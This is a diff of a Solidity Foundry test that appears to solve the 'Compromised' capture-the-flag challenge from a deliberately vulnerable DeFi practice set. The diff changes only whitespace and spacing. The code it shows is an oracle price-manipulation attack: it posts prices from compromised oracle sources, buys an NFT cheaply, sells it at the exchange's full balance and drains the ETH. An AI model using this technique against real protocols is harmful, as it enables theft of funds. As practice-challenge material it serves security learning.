@@ -25,7 +25,7 @@ contract CompromisedChallenge is Test {
 
     address constant address1 = 0x188Ea627E3531Db590e6f1D71ED83628d1933088;
     address constant address2 = 0xA417D473c40a4d42BAd35f147c21eEa7973539D8;
-       
+
     address[] sources = [
         0x188Ea627E3531Db590e6f1D71ED83628d1933088,
         0xA417D473c40a4d42BAd35f147c21eEa7973539D8,
@@ -90,12 +90,12 @@ contract CompromisedChallenge is Test {
         oracle.postPrice("DVNFT", newNftPrice);
         uint256 priceNft = oracle.getMedianPrice("DVNFT");
         console2.log("price after first post:", priceNft);
-       
-        // 2. player buy the NFT 
+
+        // 2. player buy the NFT
         vm.prank(player);
         uint256 Id = exchange.buyOne{value: newNftPrice}();
 
-        //3. change NFT price to the pool balance 
+        //3. change NFT price to the pool balance
         vm.prank(address1);
         oracle.postPrice("DVNFT", INITIAL_NFT_PRICE + newNftPrice);
         vm.prank(address2);
@@ -110,21 +110,17 @@ contract CompromisedChallenge is Test {
         exchange.sellOne(Id);
 
         //5. transfer nft price to recovery address
-        (bool success,) = recovery.call{value:EXCHANGE_INITIAL_ETH_BALANCE}("");
+        (bool success,) = recovery.call{value: EXCHANGE_INITIAL_ETH_BALANCE}("");
         vm.stopPrank();
 
         // 6. set the nft price to initial price
-         vm.prank(address1);
+        vm.prank(address1);
         oracle.postPrice("DVNFT", INITIAL_NFT_PRICE);
 
-        console2.log("exchange balance:",address(exchange).balance);
-        console2.log("recovery balance:",recovery.balance);
-        console2.log("nft.balanceOf(player):",nft.balanceOf(player));
-        console2.log("oracle.getMedianPrice(\"DVNFT\"):",oracle.getMedianPrice("DVNFT"));
-
-
-        
-        
+        console2.log("exchange balance:", address(exchange).balance);
+        console2.log("recovery balance:", recovery.balance);
+        console2.log("nft.balanceOf(player):", nft.balanceOf(player));
+        console2.log("oracle.getMedianPrice(\"DVNFT\"):", oracle.getMedianPrice("DVNFT"));
     }
 
     /**
